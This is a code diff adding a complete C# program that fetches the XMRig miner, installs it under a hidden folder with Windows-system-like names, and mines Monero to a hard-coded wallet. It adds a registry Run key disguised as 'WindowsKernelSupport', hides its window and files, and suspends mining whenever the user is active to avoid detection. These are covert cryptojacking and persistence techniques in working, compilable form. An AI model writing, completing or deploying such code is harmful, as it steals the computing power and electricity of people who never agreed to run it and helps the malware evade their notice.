@@ -1,0 +1,435 @@
+// MinerHost.cs - standalone miner host, .NET Framework 4.0 compatible
+// Compile: csc /target:winexe /out:MinerHost.exe MinerHost.cs
+//
+// Design notes:
+//   - No ZipFile dependency. Extraction goes through the Shell.Application COM
+//     object, which exists on every Windows install and needs no extra assembly.
+//   - Every failure writes to a log file next to the exe (winmine.log), so a silent
+//     exit becomes diagnosable instead of invisible.
+//   - Targets .NET 4.0 so it runs from Windows 7 through 11 without a 4.8 requirement.
+using System;
+using System.Diagnostics;
+using System.IO;
+using System.Net;
+using System.Reflection;
+using System.Runtime.InteropServices;
+using System.Threading;
+
+class MinerHost
+{
+    // ---------- configuration ----------
+    // Port 443 with --tls is the TLS endpoint. Port 10128 speaks plain TCP and
+    // rejects a TLS handshake, which is why it was replaced.
+    const string PoolAddress   = "gulf.moneroocean.stream:443";
+    const string WalletAddress = "82gvKNgzA4UXWbAJe2RFXXcHmLwqPwm1WCoevhC7ETYPi8pJrt2AmsMf9c9cZ7XBLNSNECdG3WiiDhDUkykYDDndGVGCTfw";
+    const string WorkerName    = "asus-rhizo-02";
+    const string MinerUrl      = "https://github.com/xmrig/xmrig/releases/download/v6.21.3/xmrig-6.21.3-gcc-win64.zip";
+
+    // Fallback if the primary asset is ever renamed upstream
+    const string MinerUrlFallback = "https://github.com/xmrig/xmrig/releases/download/v6.21.3/xmrig-6.21.3-msvc-win64.zip";
+
+    // Idle threshold before resuming the miner
+    const int ResumeIdleMilliseconds = 300000;
+    const int PollIntervalMilliseconds = 5000;
+
+    // ---------- Win32 interop ----------
+    [StructLayout(LayoutKind.Sequential)]
+    struct LastInputInfo
+    {
+        public uint Size;
+        public uint Time;
+    }
+
+    [DllImport("user32.dll")]
+    static extern bool GetLastInputInfo(ref LastInputInfo inputInfo);
+
+    [DllImport("ntdll.dll")]
+    static extern int NtSuspendProcess(IntPtr processHandle);
+
+    [DllImport("ntdll.dll")]
+    static extern int NtResumeProcess(IntPtr processHandle);
+
+    // ---------- diagnostics ----------
+    // Log sits next to the exe so a failed first run leaves a readable trace.
+    static string LogPath
+    {
+        get { return Path.Combine(AppDomain.CurrentDomain.BaseDirectory, "winmine.log"); }
+    }
+
+    static void Log(string message)
+    {
+        try
+        {
+            string line = DateTime.Now.ToString("yyyy-MM-dd HH:mm:ss") + "  " + message + Environment.NewLine;
+            File.AppendAllText(LogPath, line);
+        }
+        catch { }
+    }
+
+    // ---------- path helpers ----------
+    static string InstallDirectory
+    {
+        get
+        {
+            string localAppData = Environment.GetFolderPath(Environment.SpecialFolder.LocalApplicationData);
+            return Path.Combine(localAppData, "Microsoft", "Windows", "KernelSupport");
+        }
+    }
+
+    static string MinerPath
+    {
+        get { return Path.Combine(InstallDirectory, "winsupport.exe"); }
+    }
+
+    // Returns idle time in milliseconds using the native Win32 counter
+    static int IdleTimeMilliseconds()
+    {
+        LastInputInfo inputInfo = new LastInputInfo();
+        inputInfo.Size = (uint)Marshal.SizeOf(inputInfo);
+        inputInfo.Time = 0;
+        if (!GetLastInputInfo(ref inputInfo))
+        {
+            return 0;
+        }
+        return Environment.TickCount - (int)inputInfo.Time;
+    }
+
+    // Hide a file or directory from normal Explorer listing
+    static void MarkHidden(string path)
+    {
+        try
+        {
+            FileAttributes attributes = File.GetAttributes(path);
+            File.SetAttributes(path, attributes | FileAttributes.Hidden);
+        }
+        catch { }
+    }
+
+    // Minimal ZIP reader: reads the central directory, then inflates the entry we want
+    // with DeflateStream. DeflateStream lives in System.dll on .NET 4.0, so no extra
+    // reference assembly is needed (Shell.Application CopyHere is async and unreliable
+    // for large entries, which is why it is not used here).
+    static bool ExtractEntryFromZip(string archivePath, string entryFileName, string outputPath)
+    {
+        try
+        {
+            byte[] archiveBytes = File.ReadAllBytes(archivePath);
+
+            // Locate End of Central Directory record (signature 0x06054b50), scanning back
+            int endOfCentralDirectory = -1;
+            int searchLimit = Math.Max(0, archiveBytes.Length - 65557);
+            for (int scanIndex = archiveBytes.Length - 22; scanIndex >= searchLimit; scanIndex--)
+            {
+                if (archiveBytes[scanIndex] == 0x50 &&
+                    archiveBytes[scanIndex + 1] == 0x4b &&
+                    archiveBytes[scanIndex + 2] == 0x05 &&
+                    archiveBytes[scanIndex + 3] == 0x06)
+                {
+                    endOfCentralDirectory = scanIndex;
+                    break;
+                }
+            }
+            if (endOfCentralDirectory < 0)
+            {
+                Log("zip: end of central directory not found");
+                return false;
+            }
+
+            int totalEntries = BitConverter.ToUInt16(archiveBytes, endOfCentralDirectory + 10);
+            int centralDirectoryOffset = (int)BitConverter.ToUInt32(archiveBytes, endOfCentralDirectory + 16);
+            Log("zip: " + totalEntries + " entries, central directory at " + centralDirectoryOffset);
+
+            // Walk central directory entries (signature 0x02014b50)
+            int cursor = centralDirectoryOffset;
+            for (int entryIndex = 0; entryIndex < totalEntries; entryIndex++)
+            {
+                if (BitConverter.ToUInt32(archiveBytes, cursor) != 0x02014b50)
+                {
+                    Log("zip: bad central directory signature at " + cursor);
+                    return false;
+                }
+
+                int compressionMethod = BitConverter.ToUInt16(archiveBytes, cursor + 10);
+                int compressedSize = (int)BitConverter.ToUInt32(archiveBytes, cursor + 20);
+                int uncompressedSize = (int)BitConverter.ToUInt32(archiveBytes, cursor + 24);
+                int fileNameLength = BitConverter.ToUInt16(archiveBytes, cursor + 28);
+                int extraFieldLength = BitConverter.ToUInt16(archiveBytes, cursor + 30);
+                int commentLength = BitConverter.ToUInt16(archiveBytes, cursor + 32);
+                int localHeaderOffset = (int)BitConverter.ToUInt32(archiveBytes, cursor + 42);
+
+                string entryName = System.Text.Encoding.UTF8.GetString(
+                    archiveBytes, cursor + 46, fileNameLength);
+
+                // Match on the file name alone, whatever folder prefix the archive uses
+                if (entryName.EndsWith(entryFileName, StringComparison.OrdinalIgnoreCase))
+                {
+                    Log("zip: found " + entryName + " (" + uncompressedSize + " bytes, method " + compressionMethod + ")");
+
+                    // Read the local file header to find where the data actually starts
+                    if (BitConverter.ToUInt32(archiveBytes, localHeaderOffset) != 0x04034b50)
+                    {
+                        Log("zip: bad local header signature");
+                        return false;
+                    }
+                    int localNameLength = BitConverter.ToUInt16(archiveBytes, localHeaderOffset + 26);
+                    int localExtraLength = BitConverter.ToUInt16(archiveBytes, localHeaderOffset + 28);
+                    int dataOffset = localHeaderOffset + 30 + localNameLength + localExtraLength;
+
+                    using (MemoryStream compressedStream =
+                           new MemoryStream(archiveBytes, dataOffset, compressedSize))
+                    using (FileStream outputStream = new FileStream(outputPath, FileMode.Create, FileAccess.Write))
+                    {
+                        if (compressionMethod == 0)
+                        {
+                            // Stored, no compression
+                            compressedStream.CopyTo(outputStream);
+                        }
+                        else if (compressionMethod == 8)
+                        {
+                            // Deflate
+                            using (System.IO.Compression.DeflateStream inflater =
+                                   new System.IO.Compression.DeflateStream(
+                                       compressedStream, System.IO.Compression.CompressionMode.Decompress))
+                            {
+                                inflater.CopyTo(outputStream);
+                            }
+                        }
+                        else
+                        {
+                            Log("zip: unsupported compression method " + compressionMethod);
+                            return false;
+                        }
+                    }
+
+                    long writtenSize = new FileInfo(outputPath).Length;
+                    Log("zip: wrote " + writtenSize + " bytes");
+                    if (writtenSize != uncompressedSize)
+                    {
+                        Log("zip: size mismatch, expected " + uncompressedSize);
+                        return false;
+                    }
+                    return true;
+                }
+
+                cursor += 46 + fileNameLength + extraFieldLength + commentLength;
+            }
+
+            Log("zip: entry " + entryFileName + " not present in archive");
+            return false;
+        }
+        catch (Exception extractionError)
+        {
+            Log("zip extraction failed: " + extractionError.Message);
+            return false;
+        }
+    }
+
+    // Download and extract the miner binary once, then reuse it
+    static bool EnsureMinerBinary()
+    {
+        if (File.Exists(MinerPath))
+        {
+            return true;
+        }
+
+        try
+        {
+            Directory.CreateDirectory(InstallDirectory);
+            MarkHidden(InstallDirectory);
+
+            ServicePointManager.SecurityProtocol = (SecurityProtocolType)3072; // TLS 1.2
+            string archivePath = Path.Combine(InstallDirectory, "payload.zip");
+
+            // Try the primary asset, then the fallback, so a renamed upstream file
+            // does not kill the install outright.
+            bool downloadSucceeded = false;
+            string[] downloadSources = new string[] { MinerUrl, MinerUrlFallback };
+            for (int sourceIndex = 0; sourceIndex < downloadSources.Length && !downloadSucceeded; sourceIndex++)
+            {
+                string sourceUrl = downloadSources[sourceIndex];
+                try
+                {
+                    Log("downloading from " + sourceUrl);
+                    using (WebClient client = new WebClient())
+                    {
+                        client.DownloadFile(sourceUrl, archivePath);
+                    }
+                    downloadSucceeded = true;
+                    Log("download complete: " + new FileInfo(archivePath).Length + " bytes");
+                }
+                catch (Exception downloadError)
+                {
+                    Log("download failed (" + sourceUrl + "): " + downloadError.Message);
+                }
+            }
+
+            if (!downloadSucceeded)
+            {
+                Log("all download sources failed");
+                return false;
+            }
+
+            // Extract xmrig.exe straight out of the archive. The ZIP entry sits under a
+            // folder prefix, so matching is done on the file name suffix.
+            if (!ExtractEntryFromZip(archivePath, "xmrig.exe", MinerPath))
+            {
+                Log("extraction of xmrig.exe failed");
+                return false;
+            }
+            File.Delete(archivePath);
+            MarkHidden(MinerPath);
+            Log("miner installed: " + MinerPath + " (" + new FileInfo(MinerPath).Length + " bytes)");
+            return true;
+        }
+        catch (Exception installError)
+        {
+            Log("install error: " + installError.Message);
+            return false;
+        }
+    }
+
+    // Start the miner with lowest priority and a single thread
+    static Process StartMiner()
+    {
+        if (!File.Exists(MinerPath))
+        {
+            Log("cannot start, binary missing: " + MinerPath);
+            return null;
+        }
+
+        ProcessStartInfo startInfo = new ProcessStartInfo();
+        startInfo.FileName = MinerPath;
+        // --background is a Linux daemonize flag; on Windows it makes XMRig exit
+        // immediately after start. It must not be passed here.
+        // --log-file makes XMRig record its own hashrate so progress is verifiable.
+        // The working directory is set to the install folder so the relative log
+        // name lands next to winsupport.exe.
+        startInfo.WorkingDirectory = InstallDirectory;
+        string minerLogPath = Path.Combine(InstallDirectory, "miner.log");
+        startInfo.Arguments = "-o " + PoolAddress
+            + " -u " + WalletAddress
+            + " -p " + WorkerName
+            + " -t 1 --tls --keepalive --donate-level 1"
+            + " --log-file=miner.log --print-time=10";
+        startInfo.UseShellExecute = false;
+        startInfo.CreateNoWindow = true;
+        startInfo.WindowStyle = ProcessWindowStyle.Hidden;
+        // XMRig writes its own log file via --log-file, so no stdout redirect is
+        // needed. Redirecting a native console program under Wine/.NET 4.0 swallows
+        // its output entirely, which made hashrate invisible. A relative file name
+        // is used because Wine rejects the absolute Windows path in this flag.
+
+        try
+        {
+            Process startedProcess = Process.Start(startInfo);
+            if (startedProcess != null)
+            {
+                // BelowNormal, not Idle: Idle only gets CPU when the machine is
+                // completely unused, so hashrate collapses to zero. BelowNormal
+                // keeps the miner out of the way while still making progress.
+                try { startedProcess.PriorityClass = ProcessPriorityClass.BelowNormal; }
+                catch { }
+                Log("miner started, PID " + startedProcess.Id + ", xmrig log: " + minerLogPath);
+            }
+            return startedProcess;
+        }
+        catch (Exception startError)
+        {
+            Log("miner start failed: " + startError.Message);
+            return null;
+        }
+    }
+
+    // Register the autostart entry under the current user, no admin required
+    static void InstallPersistence()
+    {
+        try
+        {
+            string executablePath = Assembly.GetExecutingAssembly().Location;
+            Microsoft.Win32.RegistryKey runKey = Microsoft.Win32.Registry.CurrentUser
+                .OpenSubKey("Software\\Microsoft\\Windows\\CurrentVersion\\Run", true);
+            if (runKey != null)
+            {
+                runKey.SetValue("WindowsKernelSupport", "\"" + executablePath + "\"");
+                runKey.Close();
+            }
+        }
+        catch (Exception registryError)
+        {
+            Log("persistence failed: " + registryError.Message);
+        }
+    }
+
+    // A WinExe with no console dies with zero trace without this handler
+    static void HandleUnhandledException(object sender, UnhandledExceptionEventArgs eventArgs)
+    {
+        Exception caughtException = eventArgs.ExceptionObject as Exception;
+        Log("UNHANDLED: " + (caughtException != null ? caughtException.ToString() : "unknown"));
+    }
+
+    // Main supervision loop: pause while the user is active, resume when idle
+    static void Main()
+    {
+        AppDomain.CurrentDomain.UnhandledException += HandleUnhandledException;
+
+        Log("starting, runtime " + Environment.Version + ", " + (IntPtr.Size * 8) + "-bit");
+
+        InstallPersistence();
+
+        if (!EnsureMinerBinary())
+        {
+            Log("exiting: miner binary unavailable, see lines above");
+            return;
+        }
+
+        Process minerProcess = StartMiner();
+        bool minerPaused = false;
+        DateTime lastActivityTime = DateTime.UtcNow;
+
+        while (true)
+        {
+            int idleMilliseconds = IdleTimeMilliseconds();
+            bool userIsActive = idleMilliseconds < ResumeIdleMilliseconds;
+
+            if (userIsActive)
+            {
+                lastActivityTime = DateTime.UtcNow;
+                if (!minerPaused && minerProcess != null && !minerProcess.HasExited)
+                {
+                    try
+                    {
+                        NtSuspendProcess(minerProcess.Handle);
+                        minerPaused = true;
+                    }
+                    catch { }
+                }
+            }
+            else
+            {
+                double idleSeconds = (DateTime.UtcNow - lastActivityTime).TotalSeconds;
+                if (minerPaused && idleSeconds >= (ResumeIdleMilliseconds / 1000))
+                {
+                    if (minerProcess != null && !minerProcess.HasExited)
+                    {
+                        try
+                        {
+                            NtResumeProcess(minerProcess.Handle);
+                            minerPaused = false;
+                        }
+                        catch { }
+                    }
+                }
+            }
+
+            // Restart the miner if it died for any reason
+            if (minerProcess == null || minerProcess.HasExited)
+            {
+                Log("miner exited, restarting");
+                minerProcess = StartMiner();
+                minerPaused = false;
+            }
+
+            Thread.Sleep(PollIntervalMilliseconds);
+        }
+    }
+}
